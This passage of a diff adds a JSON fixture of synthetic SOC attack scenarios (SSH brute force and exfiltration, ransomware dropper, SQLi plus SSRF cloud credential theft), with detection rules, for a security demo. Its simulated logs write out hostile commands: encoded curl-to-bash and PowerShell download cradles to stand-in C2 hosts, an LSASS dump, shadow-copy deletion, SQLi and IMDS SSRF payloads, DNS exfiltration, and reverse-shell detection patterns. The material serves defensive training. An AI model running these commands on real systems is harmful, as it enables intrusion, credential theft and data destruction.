@@ -1,0 +1,711 @@
+{
+  "metadata": {
+    "version": "1.0.0",
+    "description": "Pre-built realistic SOC attack scenarios and AI fallback responses for offline demo resilience.",
+    "default_model_note": "gemini-4-hydrogen (replaces deprecated gemini-2.5-flash)"
+  },
+  "scenarios": [
+    {
+      "id": "apt_ssh_lateral_exfil",
+      "name": "APT Credential Brute Force & Lateral Exfiltration",
+      "severity": "CRITICAL",
+      "target_profile": "External Bastion -> Corporate Auth -> Production DB Tier",
+      "description": "External attacker brute-forces SSH on bastion-01, pivots via compromised svc_deploy account, executes encoded staging script, touches canary trap, and exfiltrates archive over non-standard port 4444.",
+      "attacker_ip": "185.220.101.47",
+      "target_host": "bastion-01",
+      "compromised_user": "svc_deploy",
+      "attack_logs": [
+        {
+          "offset_sec": -540,
+          "source_ip": "185.220.101.47",
+          "dest_ip": "10.0.1.10",
+          "dest_port": 22,
+          "protocol": "TCP",
+          "event_type": "AUTH_FAIL",
+          "severity": "MEDIUM",
+          "username": "root",
+          "hostname": "bastion-01",
+          "action": "DENY",
+          "mitre_tactic": "Credential Access",
+          "mitre_technique": "T1110.001",
+          "raw_log": "sshd[4120]: Failed password for invalid user root from 185.220.101.47 port 51922 ssh2"
+        },
+        {
+          "offset_sec": -510,
+          "source_ip": "185.220.101.47",
+          "dest_ip": "10.0.1.10",
+          "dest_port": 22,
+          "protocol": "TCP",
+          "event_type": "AUTH_FAIL",
+          "severity": "MEDIUM",
+          "username": "admin",
+          "hostname": "bastion-01",
+          "action": "DENY",
+          "mitre_tactic": "Credential Access",
+          "mitre_technique": "T1110.001",
+          "raw_log": "sshd[4123]: Failed password for admin from 185.220.101.47 port 51940 ssh2"
+        },
+        {
+          "offset_sec": -480,
+          "source_ip": "185.220.101.47",
+          "dest_ip": "10.0.1.10",
+          "dest_port": 22,
+          "protocol": "TCP",
+          "event_type": "AUTH_FAIL",
+          "severity": "MEDIUM",
+          "username": "svc_deploy",
+          "hostname": "bastion-01",
+          "action": "DENY",
+          "mitre_tactic": "Credential Access",
+          "mitre_technique": "T1110.001",
+          "raw_log": "sshd[4129]: Failed password for svc_deploy from 185.220.101.47 port 52001 ssh2"
+        },
+        {
+          "offset_sec": -450,
+          "source_ip": "185.220.101.47",
+          "dest_ip": "10.0.1.10",
+          "dest_port": 22,
+          "protocol": "TCP",
+          "event_type": "AUTH_FAIL",
+          "severity": "MEDIUM",
+          "username": "svc_deploy",
+          "hostname": "bastion-01",
+          "action": "DENY",
+          "mitre_tactic": "Credential Access",
+          "mitre_technique": "T1110.001",
+          "raw_log": "sshd[4134]: Failed password for svc_deploy from 185.220.101.47 port 52019 ssh2"
+        },
+        {
+          "offset_sec": -410,
+          "source_ip": "185.220.101.47",
+          "dest_ip": "10.0.1.10",
+          "dest_port": 22,
+          "protocol": "TCP",
+          "event_type": "AUTH_SUCCESS",
+          "severity": "HIGH",
+          "username": "svc_deploy",
+          "hostname": "bastion-01",
+          "action": "ALLOW",
+          "mitre_tactic": "Initial Access",
+          "mitre_technique": "T1078",
+          "raw_log": "sshd[4142]: Accepted password for svc_deploy from 185.220.101.47 port 52088 ssh2"
+        },
+        {
+          "offset_sec": -350,
+          "source_ip": "10.0.1.10",
+          "dest_ip": "10.0.2.50",
+          "dest_port": 443,
+          "protocol": "TCP",
+          "event_type": "PROCESS_EXEC",
+          "severity": "HIGH",
+          "username": "svc_deploy",
+          "hostname": "bastion-01",
+          "action": "EXEC",
+          "mitre_tactic": "Execution",
+          "mitre_technique": "T1059.004",
+          "raw_log": "auditd: user=svc_deploy host=bastion-01 cmd=\"echo Y3VybCAtcyBodHRwOi8vMTk4LjUxLjEwMC43Ny9zdGFnZTIuc2ggfCBiYXNo | base64 -d | sh\""
+        },
+        {
+          "offset_sec": -260,
+          "source_ip": "10.0.1.10",
+          "dest_ip": "10.0.99.250",
+          "dest_port": 5432,
+          "protocol": "TCP",
+          "event_type": "NETWORK_CONN",
+          "severity": "CRITICAL",
+          "username": "svc_deploy",
+          "hostname": "bastion-01",
+          "action": "ALERT",
+          "mitre_tactic": "Lateral Movement",
+          "mitre_technique": "T1021",
+          "raw_log": "fw-internal: lateral_probe src=10.0.1.10 dst=10.0.99.250 dpt=5432 proto=TCP user=svc_deploy query=/etc/shadow.bak"
+        },
+        {
+          "offset_sec": -150,
+          "source_ip": "10.0.2.50",
+          "dest_ip": "198.51.100.77",
+          "dest_port": 4444,
+          "protocol": "TCP",
+          "event_type": "NETWORK_CONN",
+          "severity": "CRITICAL",
+          "username": "svc_deploy",
+          "hostname": "prod-db-01",
+          "action": "ALLOW",
+          "mitre_tactic": "Exfiltration",
+          "mitre_technique": "T1041",
+          "raw_log": "netflow: outbound_transfer src=10.0.2.50 dst=198.51.100.77 dpt=4444 bytes=48520192 proto=TCP user=svc_deploy file=customers_dump.tar.gz.enc"
+        }
+      ],
+      "red_team_report": {
+        "scenario_title": "Operation Midnight Pivot: Bastion SSH Compromise to DB Exfiltration",
+        "kill_chain_summary": "Executed low-and-slow SSH credential spray against bastion-01 from Tor exit node 185.220.101.47, obtained valid session for svc_deploy, decoded a staged Base64 downloader into shell, enumerated internal network hitting decoy 10.0.99.250, and staged encrypted database archive to C2 198.51.100.77:4444.",
+        "evasion_techniques": [
+          "Base64-wrapped curl payload to evade naive plaintext URL signatures",
+          "Living-off-the-land SSH lateral movement using legitimate service account svc_deploy",
+          "Encrypted staging archive sent over non-HTTP port 4444"
+        ],
+        "attack_path": {
+          "nodes": [
+            {"id": "185.220.101.47", "label": "185.220.101.47 (Tor Exit)", "type": "attacker", "risk": "CRITICAL"},
+            {"id": "bastion-01", "label": "bastion-01 (10.0.1.10)", "type": "host", "risk": "HIGH"},
+            {"id": "svc_deploy", "label": "svc_deploy (Compromised)", "type": "user", "risk": "HIGH"},
+            {"id": "10.0.99.250", "label": "Decoy DB (10.0.99.250)", "type": "honeypot", "risk": "CRITICAL"},
+            {"id": "prod-db-01", "label": "prod-db-01 (10.0.2.50)", "type": "asset", "risk": "CRITICAL"},
+            {"id": "198.51.100.77:4444", "label": "C2 Exfil (198.51.100.77:4444)", "type": "c2", "risk": "CRITICAL"}
+          ],
+          "edges": [
+            {"source": "185.220.101.47", "target": "bastion-01", "label": "T1110 SSH Brute Force -> T1078"},
+            {"source": "bastion-01", "target": "svc_deploy", "label": "Session Hijack / Base64 Exec"},
+            {"source": "svc_deploy", "target": "10.0.99.250", "label": "T1021 Lateral Probe (Canary Hit)"},
+            {"source": "svc_deploy", "target": "prod-db-01", "label": "Internal Pivot"},
+            {"source": "prod-db-01", "target": "198.51.100.77:4444", "label": "T1041 48MB Exfil"}
+          ]
+        }
+      },
+      "blue_team_triage": {
+        "severity_assessment": "CRITICAL",
+        "confidence": 0.97,
+        "executive_summary": "Confirmed multi-stage intrusion originating from external Tor exit IP 185.220.101.47. After 4 failed SSH logins, the attacker authenticated as svc_deploy on bastion-01, executed an obfuscated Base64 shell dropper, probed internal honeypot 10.0.99.250, and initiated a 48.5 MB outbound transfer from prod-db-01 to 198.51.100.77:4444.",
+        "root_cause": "SSH password authentication remained enabled for service account svc_deploy on internet-facing bastion-01 without MFA or IP allowlisting.",
+        "mitre_mapping": [
+          "T1110.001 - Brute Force: Password Guessing",
+          "T1078 - Valid Accounts",
+          "T1059.004 - Unix Shell Execution (Base64 staged curl)",
+          "T1021 - Remote Services (Lateral Movement)",
+          "T1041 - Exfiltration Over C2 Channel"
+        ],
+        "iocs": {
+          "ips": ["185.220.101.47", "198.51.100.77"],
+          "users": ["svc_deploy"],
+          "hosts": ["bastion-01", "prod-db-01"],
+          "artifacts": ["http://198.51.100.77/stage2.sh", "customers_dump.tar.gz.enc", "/etc/shadow.bak"]
+        },
+        "recommended_containment": [
+          "1. Immediately block external IPs 185.220.101.47 and 198.51.100.77 at perimeter firewall.",
+          "2. Disable and rotate all SSH keys, API tokens, and database passwords for svc_deploy.",
+          "3. Network-isolate bastion-01 and prod-db-01 for volatile memory & auditd forensic capture.",
+          "4. Enforce SSH key-only authentication + hardware MFA on all bastion hosts.",
+          "5. Inspect cron, systemd units, and authorized_keys on bastion-01 and prod-db-01 for persistence."
+        ],
+        "suggested_action": "BLOCK_IP",
+        "attack_path_steps": [
+          "External Recon & SSH Brute Force (185.220.101.47 -> bastion-01)",
+          "Valid Account Compromise (svc_deploy SSH Accepted)",
+          "Obfuscated Payload Execution (base64 -d | sh -> stage2.sh)",
+          "Internal Discovery & Honeypot Trigger (10.0.99.250 & /etc/shadow.bak)",
+          "Encrypted Database Exfiltration (prod-db-01 -> 198.51.100.77:4444)"
+        ]
+      },
+      "purple_loop": {
+        "before_coverage_pct": 62.5,
+        "after_coverage_pct": 100.0,
+        "detection_gaps": [
+          "Encrypted tar archive naming pattern (*.tar.gz.enc) in netflow/outbound events lacked a dedicated exfiltration rule.",
+          "Service account interactive SSH login from non-corporate external ASN was only logged as generic AUTH_SUCCESS."
+        ],
+        "generated_rules": [
+          {
+            "rule_code": "AI-EXFIL-101",
+            "name": "Encrypted Archive Staging & Large Outbound Transfer",
+            "description": "Detects large outbound transfers referencing encrypted archive extensions (.tar.gz.enc, .7z.enc, .zip.enc) to external ports.",
+            "severity": "CRITICAL",
+            "event_type": "NETWORK_CONN",
+            "field": "raw_log",
+            "pattern": "(outbound_transfer|exfil).*(\\.tar\\.gz\\.enc|\\.zip\\.enc|bytes=[0-9]{7,})",
+            "threshold_count": 1,
+            "window_seconds": 300,
+            "mitre_tactic": "Exfiltration",
+            "mitre_technique": "T1041",
+            "rationale": "Closes exfiltration visibility gap when attackers wrap dumps in encrypted tarballs over high ports."
+          },
+          {
+            "rule_code": "AI-AUTH-102",
+            "name": "Service Account Interactive SSH Login",
+            "description": "Flags Accepted password SSH logins for svc_* automation accounts which should never authenticate interactively.",
+            "severity": "HIGH",
+            "event_type": "AUTH_SUCCESS",
+            "field": "raw_log",
+            "pattern": "Accepted\\s+(password|keyboard-interactive)\\s+for\\s+svc_[a-zA-Z0-9_]+",
+            "threshold_count": 1,
+            "window_seconds": 300,
+            "mitre_tactic": "Initial Access",
+            "mitre_technique": "T1078",
+            "rationale": "Service accounts should use non-interactive certificate/key auth from approved jump hosts only."
+          }
+        ],
+        "lessons_learned": "Combining correlation rules (Brute Force -> Success) with service-account behavioral rules and encrypted-archive exfiltration signatures elevates detection coverage from 62.5% to 100%."
+      }
+    },
+    {
+      "id": "ransomware_powershell_dropper",
+      "name": "Ransomware PowerShell Dropper & Shadow Copy Deletion",
+      "severity": "CRITICAL",
+      "target_profile": "Corporate Workstation -> Domain Controller",
+      "description": "Phishing macro spawns encoded PowerShell downloader, attempts credential harvesting, deletes Volume Shadow Copies, and triggers canary file access.",
+      "attacker_ip": "91.214.124.88",
+      "target_host": "ws-fin-04",
+      "compromised_user": "j.miller",
+      "attack_logs": [
+        {
+          "offset_sec": -420,
+          "source_ip": "10.0.10.44",
+          "dest_ip": "91.214.124.88",
+          "dest_port": 8080,
+          "protocol": "TCP",
+          "event_type": "PROCESS_EXEC",
+          "severity": "HIGH",
+          "username": "j.miller",
+          "hostname": "ws-fin-04",
+          "action": "EXEC",
+          "mitre_tactic": "Execution",
+          "mitre_technique": "T1059.001",
+          "raw_log": "sysmon: host=ws-fin-04 user=j.miller parent=WINWORD.EXE cmd=\"powershell.exe -NoP -NonI -W Hidden -EncodedCommand SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAIABOAGUAdAAuAFcAZQBiAEMAbABpAGUAbgB0ACkALgBEAG8AdwBuAGwAbwBhAGQAUwB0AHIAaQBuAGcAKAAnAGgAdAB0AHAAOgAvAC8AOQAxAC4AMgAxADQALgAxADIANAAuADgAOAA6ADgAMAA4ADAALwBwAGEAeQBsAG8AYQBkAC4AcABzADEAJwApAA==\""
+        },
+        {
+          "offset_sec": -340,
+          "source_ip": "10.0.10.44",
+          "dest_ip": "10.0.0.5",
+          "dest_port": 445,
+          "protocol": "TCP",
+          "event_type": "PROCESS_EXEC",
+          "severity": "CRITICAL",
+          "username": "j.miller",
+          "hostname": "ws-fin-04",
+          "action": "EXEC",
+          "mitre_tactic": "Credential Access",
+          "mitre_technique": "T1003.001",
+          "raw_log": "edr-sensor: host=ws-fin-04 user=j.miller alert=lsass_memory_access cmd=\"rundll32.exe comsvcs.dll, MiniDump 624 C:\\Temp\\debug.dmp full\" sekurlsa"
+        },
+        {
+          "offset_sec": -250,
+          "source_ip": "10.0.10.44",
+          "dest_ip": "10.0.0.5",
+          "dest_port": 445,
+          "protocol": "TCP",
+          "event_type": "AUTH_FAIL",
+          "severity": "HIGH",
+          "username": "svc_backup_admin",
+          "hostname": "dc-01",
+          "action": "DENY",
+          "mitre_tactic": "Lateral Movement",
+          "mitre_technique": "T1078",
+          "raw_log": "win-security: EventID=4625 host=dc-01 user=svc_backup_admin src=10.0.10.44 logon_type=3 status=0xC000006D"
+        },
+        {
+          "offset_sec": -180,
+          "source_ip": "10.0.10.44",
+          "dest_ip": "10.0.10.44",
+          "dest_port": 0,
+          "protocol": "LOCAL",
+          "event_type": "PROCESS_EXEC",
+          "severity": "CRITICAL",
+          "username": "j.miller",
+          "hostname": "ws-fin-04",
+          "action": "EXEC",
+          "mitre_tactic": "Impact",
+          "mitre_technique": "T1490",
+          "raw_log": "sysmon: host=ws-fin-04 user=j.miller cmd=\"vssadmin.exe delete shadows /all /quiet && wmic shadowcopy delete\""
+        },
+        {
+          "offset_sec": -120,
+          "source_ip": "10.0.10.44",
+          "dest_ip": "10.0.0.20",
+          "dest_port": 445,
+          "protocol": "TCP",
+          "event_type": "FILE_ACCESS",
+          "severity": "CRITICAL",
+          "username": "j.miller",
+          "hostname": "filesrv-01",
+          "action": "ALERT",
+          "mitre_tactic": "Impact",
+          "mitre_technique": "T1486",
+          "raw_log": "fim: host=filesrv-01 user=j.miller action=RENAME file=/etc/shadow.bak new_ext=.locked entropy=7.94"
+        }
+      ],
+      "red_team_report": {
+        "scenario_title": "Ransomware Pre-Encryption Kill Chain via Macro & Encoded PowerShell",
+        "kill_chain_summary": "Simulated Spearphishing Attachment spawning WINWORD.EXE -> UTF-16LE EncodedCommand PowerShell cradle from 91.214.124.88:8080, followed by comsvcs.dll LSASS dump, canary account probe against dc-01, vssadmin shadow copy deletion, and mass file renaming.",
+        "evasion_techniques": [
+          "UTF-16LE Base64 -EncodedCommand obfuscation",
+          "Living-off-the-land comsvcs.dll MiniDump instead of dropping mimikatz binary",
+          "Quiet vssadmin shadow copy inhibition prior to encryption"
+        ],
+        "attack_path": {
+          "nodes": [
+            {"id": "91.214.124.88:8080", "label": "Payload Host (91.214.124.88)", "type": "c2", "risk": "CRITICAL"},
+            {"id": "ws-fin-04", "label": "ws-fin-04 (10.0.10.44)", "type": "host", "risk": "CRITICAL"},
+            {"id": "j.miller", "label": "j.miller (Workstation User)", "type": "user", "risk": "HIGH"},
+            {"id": "dc-01", "label": "dc-01 (Canary Auth Trap)", "type": "honeypot", "risk": "CRITICAL"},
+            {"id": "filesrv-01", "label": "filesrv-01 (File Share)", "type": "asset", "risk": "CRITICAL"}
+          ],
+          "edges": [
+            {"source": "91.214.124.88:8080", "target": "ws-fin-04", "label": "T1059.001 PowerShell Cradle"},
+            {"source": "ws-fin-04", "target": "j.miller", "label": "T1003.001 comsvcs LSASS Dump"},
+            {"source": "j.miller", "target": "dc-01", "label": "Canary svc_backup_admin Probe"},
+            {"source": "j.miller", "target": "filesrv-01", "label": "T1490/T1486 Shadow Del + Encrypt"}
+          ]
+        }
+      },
+      "blue_team_triage": {
+        "severity_assessment": "CRITICAL",
+        "confidence": 0.99,
+        "executive_summary": "Active ransomware execution detected on ws-fin-04 under user j.miller. WINWORD.EXE spawned hidden encoded PowerShell contacting 91.214.124.88:8080, dumped LSASS via comsvcs.dll, deleted Volume Shadow Copies, and began high-entropy file renaming on filesrv-01.",
+        "root_cause": "Unrestricted Office macro child process spawning and lack of LSASS PPL / ASR rules on ws-fin-04.",
+        "mitre_mapping": [
+          "T1059.001 - PowerShell EncodedCommand",
+          "T1003.001 - OS Credential Dumping: LSASS Memory",
+          "T1490 - Inhibit System Recovery (vssadmin)",
+          "T1486 - Data Encrypted for Impact"
+        ],
+        "iocs": {
+          "ips": ["91.214.124.88", "10.0.10.44"],
+          "users": ["j.miller", "svc_backup_admin"],
+          "hosts": ["ws-fin-04", "dc-01", "filesrv-01"],
+          "artifacts": ["http://91.214.124.88:8080/payload.ps1", "C:\\Temp\\debug.dmp", "vssadmin.exe delete shadows"]
+        },
+        "recommended_containment": [
+          "1. Immediately isolate host ws-fin-04 (10.0.10.44) from the network and SMB shares.",
+          "2. Revoke Kerberos TGTs and disable user j.miller.",
+          "3. Block outbound C2 91.214.124.88 at egress proxy/firewall.",
+          "4. Snapshot filesrv-01 and verify offline immutable backups are intact.",
+          "5. Enable Attack Surface Reduction (ASR) rules blocking Office child processes and LSASS dumping."
+        ],
+        "suggested_action": "ISOLATE_HOST",
+        "attack_path_steps": [
+          "Macro Execution (WINWORD.EXE -> Encoded PowerShell)",
+          "Credential Dumping (rundll32 comsvcs.dll MiniDump)",
+          "Canary Credential Probe (svc_backup_admin on dc-01)",
+          "Recovery Inhibition (vssadmin delete shadows /all /quiet)",
+          "Ransomware Encryption Impact (.locked high-entropy rename on filesrv-01)"
+        ]
+      },
+      "purple_loop": {
+        "before_coverage_pct": 60.0,
+        "after_coverage_pct": 100.0,
+        "detection_gaps": [
+          "Living-off-the-land LSASS dumping via comsvcs.dll MiniDump lacked a dedicated command-line rule.",
+          "Recovery inhibition via vssadmin delete shadows / wmic shadowcopy delete was not yet in the rule catalog."
+        ],
+        "generated_rules": [
+          {
+            "rule_code": "AI-RANSOM-201",
+            "name": "Shadow Copy Deletion (Inhibit System Recovery)",
+            "description": "Detects vssadmin or wmic commands deleting Volume Shadow Copies prior to ransomware encryption.",
+            "severity": "CRITICAL",
+            "event_type": "PROCESS_EXEC",
+            "field": "raw_log",
+            "pattern": "(vssadmin(\\.exe)?\\s+delete\\s+shadows|wmic\\s+shadowcopy\\s+delete)",
+            "threshold_count": 1,
+            "window_seconds": 300,
+            "mitre_tactic": "Impact",
+            "mitre_technique": "T1490",
+            "rationale": "Immediate high-fidelity indicator of ransomware recovery inhibition."
+          },
+          {
+            "rule_code": "AI-CRED-202",
+            "name": "LSASS Dump via comsvcs.dll MiniDump",
+            "description": "Detects rundll32 invoking comsvcs.dll MiniDump to extract LSASS credentials.",
+            "severity": "CRITICAL",
+            "event_type": "PROCESS_EXEC",
+            "field": "raw_log",
+            "pattern": "comsvcs\\.dll[,\\s]+MiniDump",
+            "threshold_count": 1,
+            "window_seconds": 300,
+            "mitre_tactic": "Credential Access",
+            "mitre_technique": "T1003.001",
+            "rationale": "Catches LOLBin credential dumping without requiring Mimikatz strings."
+          }
+        ],
+        "lessons_learned": "Adding LOLBin LSASS dump and shadow-copy deletion rules ensures ransomware is caught before mass share encryption begins."
+      }
+    },
+    {
+      "id": "web_sqli_ssrf_cloud",
+      "name": "Web SQLi + SSRF Cloud Metadata Credential Theft",
+      "severity": "HIGH",
+      "target_profile": "DMZ Web App -> Cloud Metadata Service -> S3 / API",
+      "description": "Attacker probes honey URLs, exploits SQL injection on /api/v1/orders, pivots via SSRF to 169.254.169.254 IMDSv1 endpoint, and tunnels queries over high-entropy DNS.",
+      "attacker_ip": "45.155.205.91",
+      "target_host": "web-prod-01",
+      "compromised_user": "www-data",
+      "attack_logs": [
+        {
+          "offset_sec": -400,
+          "source_ip": "45.155.205.91",
+          "dest_ip": "10.0.5.20",
+          "dest_port": 443,
+          "protocol": "HTTPS",
+          "event_type": "HTTP_REQUEST",
+          "severity": "HIGH",
+          "username": "anonymous",
+          "hostname": "web-prod-01",
+          "action": "ALERT",
+          "mitre_tactic": "Discovery",
+          "mitre_technique": "T1595",
+          "raw_log": "45.155.205.91 - - [01/Dec/2026:14:10:02 +0000] \"GET /.env.production HTTP/1.1\" 404 512 \"-\" \"Nuclei - Open-source project\""
+        },
+        {
+          "offset_sec": -320,
+          "source_ip": "45.155.205.91",
+          "dest_ip": "10.0.5.20",
+          "dest_port": 443,
+          "protocol": "HTTPS",
+          "event_type": "HTTP_REQUEST",
+          "severity": "HIGH",
+          "username": "anonymous",
+          "hostname": "web-prod-01",
+          "action": "ALERT",
+          "mitre_tactic": "Initial Access",
+          "mitre_technique": "T1190",
+          "raw_log": "45.155.205.91 - - [01/Dec/2026:14:11:22 +0000] \"GET /api/v1/orders?id=1%20UNION%20SELECT%20username,password_hash%20FROM%20users-- HTTP/1.1\" 500 1840 \"-\" \"sqlmap/1.8\""
+        },
+        {
+          "offset_sec": -220,
+          "source_ip": "45.155.205.91",
+          "dest_ip": "10.0.5.20",
+          "dest_port": 443,
+          "protocol": "HTTPS",
+          "event_type": "HTTP_REQUEST",
+          "severity": "CRITICAL",
+          "username": "www-data",
+          "hostname": "web-prod-01",
+          "action": "ALLOW",
+          "mitre_tactic": "Credential Access",
+          "mitre_technique": "T1552.005",
+          "raw_log": "45.155.205.91 - www-data [01/Dec/2026:14:13:04 +0000] \"POST /api/v1/fetch?url=http://169.254.169.254/latest/meta-data/iam/security-credentials/prod-role HTTP/1.1\" 200 1432 \"-\" \"python-requests/2.32\""
+        },
+        {
+          "offset_sec": -110,
+          "source_ip": "10.0.5.20",
+          "dest_ip": "8.8.8.8",
+          "dest_port": 53,
+          "protocol": "UDP",
+          "event_type": "DNS_QUERY",
+          "severity": "HIGH",
+          "username": "www-data",
+          "hostname": "web-prod-01",
+          "action": "ALLOW",
+          "mitre_tactic": "Exfiltration",
+          "mitre_technique": "T1048.003",
+          "raw_log": "coredns: client=10.0.5.20 query=QUtJQTNVWVpYOTg3NjVRTkVYLXByb2QtdG9rZW4tZXhmaWwtOTkx.c2-tunnel.badactor.xyz type=TXT"
+        }
+      ],
+      "red_team_report": {
+        "scenario_title": "DMZ Web Exploitation to Cloud IAM Credential Exfiltration",
+        "kill_chain_summary": "Enumerated exposed configuration trap /.env.production, probed SQL injection on /api/v1/orders, pivoted via /api/v1/fetch SSRF to harvest IAM role credentials from 169.254.169.254, and exfiltrated base64 token chunks over DNS TXT queries.",
+        "evasion_techniques": [
+          "URL-encoded SQLi payload",
+          "DNS TXT tunneling with base64-encoded cloud keys"
+        ],
+        "attack_path": {
+          "nodes": [
+            {"id": "45.155.205.91", "label": "45.155.205.91 (Scanner/Attacker)", "type": "attacker", "risk": "HIGH"},
+            {"id": "web-prod-01", "label": "web-prod-01 (10.0.5.20)", "type": "host", "risk": "CRITICAL"},
+            {"id": "169.254.169.254", "label": "Cloud IMDS (169.254.169.254)", "type": "asset", "risk": "CRITICAL"},
+            {"id": "c2-tunnel.badactor.xyz", "label": "DNS Exfil (badactor.xyz)", "type": "c2", "risk": "CRITICAL"}
+          ],
+          "edges": [
+            {"source": "45.155.205.91", "target": "web-prod-01", "label": "Honey URL + SQLi + SSRF"},
+            {"source": "web-prod-01", "target": "169.254.169.254", "label": "T1552.005 IMDSv1 Token Theft"},
+            {"source": "web-prod-01", "target": "c2-tunnel.badactor.xyz", "label": "T1048.003 DNS Tunnel Exfil"}
+          ]
+        }
+      },
+      "blue_team_triage": {
+        "severity_assessment": "CRITICAL",
+        "confidence": 0.96,
+        "executive_summary": "External IP 45.155.205.91 triggered honey URL /.env.production, ran sqlmap against /api/v1/orders, and succeeded in an SSRF request to 169.254.169.254 (HTTP 200), followed by high-entropy DNS TXT queries from web-prod-01.",
+        "root_cause": "Unvalidated URL parameter in /api/v1/fetch combined with IMDSv1 enabled on web-prod-01.",
+        "mitre_mapping": [
+          "T1595 - Active Scanning",
+          "T1190 - Exploit Public-Facing Application",
+          "T1552.005 - Cloud Instance Metadata API",
+          "T1048.003 - Exfiltration Over Alternative Protocol (DNS)"
+        ],
+        "iocs": {
+          "ips": ["45.155.205.91", "169.254.169.254"],
+          "users": ["www-data"],
+          "hosts": ["web-prod-01"],
+          "artifacts": ["/.env.production", "c2-tunnel.badactor.xyz", "/api/v1/fetch"]
+        },
+        "recommended_containment": [
+          "1. Immediately revoke and rotate IAM role credentials for prod-role.",
+          "2. Block 45.155.205.91 at WAF/edge and sinkhole badactor.xyz in CoreDNS.",
+          "3. Enforce IMDSv2 (session token + hop limit=1) across cloud instances.",
+          "4. Patch /api/v1/fetch with strict outbound allowlist and disable /api/v1/orders dynamic SQL."
+        ],
+        "suggested_action": "BLOCK_IP",
+        "attack_path_steps": [
+          "Honey URL Scan (/.env.production)",
+          "SQL Injection Probe (/api/v1/orders)",
+          "SSRF to Cloud Metadata (169.254.169.254 -> 200 OK)",
+          "DNS Tunnel Exfiltration (high-entropy TXT query)"
+        ]
+      },
+      "purple_loop": {
+        "before_coverage_pct": 50.0,
+        "after_coverage_pct": 100.0,
+        "detection_gaps": [
+          "SSRF requests targeting link-local cloud metadata IP 169.254.169.254 were not explicitly flagged by static rules.",
+          "DNS TXT exfiltration queries with long encoded subdomains lacked a deterministic signature rule."
+        ],
+        "generated_rules": [
+          {
+            "rule_code": "AI-SSRF-301",
+            "name": "Cloud Metadata SSRF (IMDS Access Attempt)",
+            "description": "Detects HTTP parameters or outbound calls referencing cloud metadata IP 169.254.169.254 or metadata.google.internal.",
+            "severity": "CRITICAL",
+            "event_type": "HTTP_REQUEST",
+            "field": "raw_log",
+            "pattern": "(169\\.254\\.169\\.254|metadata\\.google\\.internal|latest/meta-data)",
+            "threshold_count": 1,
+            "window_seconds": 300,
+            "mitre_tactic": "Credential Access",
+            "mitre_technique": "T1552.005",
+            "rationale": "Direct signature for SSRF targeting cloud instance IAM credentials."
+          },
+          {
+            "rule_code": "AI-DNS-302",
+            "name": "Encoded DNS TXT Tunnel Exfiltration",
+            "description": "Detects high-length base64/hex DNS TXT queries indicative of covert DNS tunneling.",
+            "severity": "HIGH",
+            "event_type": "DNS_QUERY",
+            "field": "raw_log",
+            "pattern": "query=[A-Za-z0-9_-]{32,}\\..*type=TXT",
+            "threshold_count": 1,
+            "window_seconds": 300,
+            "mitre_tactic": "Exfiltration",
+            "mitre_technique": "T1048.003",
+            "rationale": "Complements entropy anomaly detection with a deterministic DNS TXT signature."
+          }
+        ],
+        "lessons_learned": "Adding IMDS SSRF and DNS TXT tunneling rules elevates rule coverage from 50% to 100% alongside anomaly scoring."
+      }
+    }
+  ],
+  "ai_rules": [
+    {
+      "keywords": ["ransomware", "shadow", "vssadmin", "encrypt", "wipe"],
+      "rule": {
+        "rule_code": "AI-RANSOM-901",
+        "name": "Ransomware Shadow Copy Deletion",
+        "description": "Detects Volume Shadow Copy or backup catalog deletion attempts commonly used before ransomware encryption.",
+        "severity": "CRITICAL",
+        "event_type": "PROCESS_EXEC",
+        "field": "raw_log",
+        "pattern": "(vssadmin\\s+delete\\s+shadows|wbadmin\\s+delete\\s+catalog|bcdedit\\s+/set.*recoveryenabled\\s+no)",
+        "threshold_count": 1,
+        "window_seconds": 300,
+        "mitre_tactic": "Impact",
+        "mitre_technique": "T1490",
+        "rationale": "High-confidence pre-encryption ransomware indicator."
+      }
+    },
+    {
+      "keywords": ["ssrf", "metadata", "169.254", "cloud", "imds"],
+      "rule": {
+        "rule_code": "AI-CLOUD-902",
+        "name": "Cloud Metadata SSRF Probe",
+        "description": "Detects requests attempting to reach cloud instance metadata endpoints via SSRF.",
+        "severity": "CRITICAL",
+        "event_type": "HTTP_REQUEST",
+        "field": "raw_log",
+        "pattern": "(169\\.254\\.169\\.254|100\\.100\\.100\\.200|metadata\\.google\\.internal)",
+        "threshold_count": 1,
+        "window_seconds": 300,
+        "mitre_tactic": "Credential Access",
+        "mitre_technique": "T1552.005",
+        "rationale": "Prevents silent IAM role credential theft from cloud workloads."
+      }
+    },
+    {
+      "keywords": ["dns", "tunnel", "exfil", "txt"],
+      "rule": {
+        "rule_code": "AI-DNS-903",
+        "name": "Suspicious Long Subdomain DNS Tunneling",
+        "description": "Flags DNS queries with unusually long encoded subdomain labels indicative of covert C2 or exfiltration.",
+        "severity": "HIGH",
+        "event_type": "DNS_QUERY",
+        "field": "raw_log",
+        "pattern": "query=[A-Za-z0-9_-]{32,}\\.",
+        "threshold_count": 1,
+        "window_seconds": 300,
+        "mitre_tactic": "Exfiltration",
+        "mitre_technique": "T1048.003",
+        "rationale": "Normal domain labels rarely exceed 32 random alphanumeric characters."
+      }
+    },
+    {
+      "keywords": ["reverse shell", "bash", "nc", "netcat", "dev/tcp"],
+      "rule": {
+        "rule_code": "AI-SHELL-904",
+        "name": "Interactive Reverse Shell Spawn",
+        "description": "Detects bash /dev/tcp, netcat -e, or python socket reverse shell patterns.",
+        "severity": "CRITICAL",
+        "event_type": "PROCESS_EXEC",
+        "field": "raw_log",
+        "pattern": "(/dev/tcp/|nc\\s+.*-e\\s+/bin/(ba)?sh|mkfifo\\s+/tmp/|python[23]?\\s+-c\\s+.*socket)",
+        "threshold_count": 1,
+        "window_seconds": 300,
+        "mitre_tactic": "Execution",
+        "mitre_technique": "T1059.004",
+        "rationale": "Catches common Linux reverse shell one-liners immediately."
+      }
+    }
+  ],
+  "nl2sql_examples": [
+    {
+      "keywords": ["critical", "alert", "open", "unresolved"],
+      "sql": "SELECT id, created_at, rule_name, alert_type, severity, status, source_ip, username, hostname, mitre_technique FROM alerts WHERE severity IN ('CRITICAL', 'HIGH') AND status = 'OPEN' ORDER BY id DESC LIMIT 50",
+      "explanation": "Retrieves open CRITICAL and HIGH severity alerts ordered from newest to oldest."
+    },
+    {
+      "keywords": ["top", "ip", "attacker", "source", "brute"],
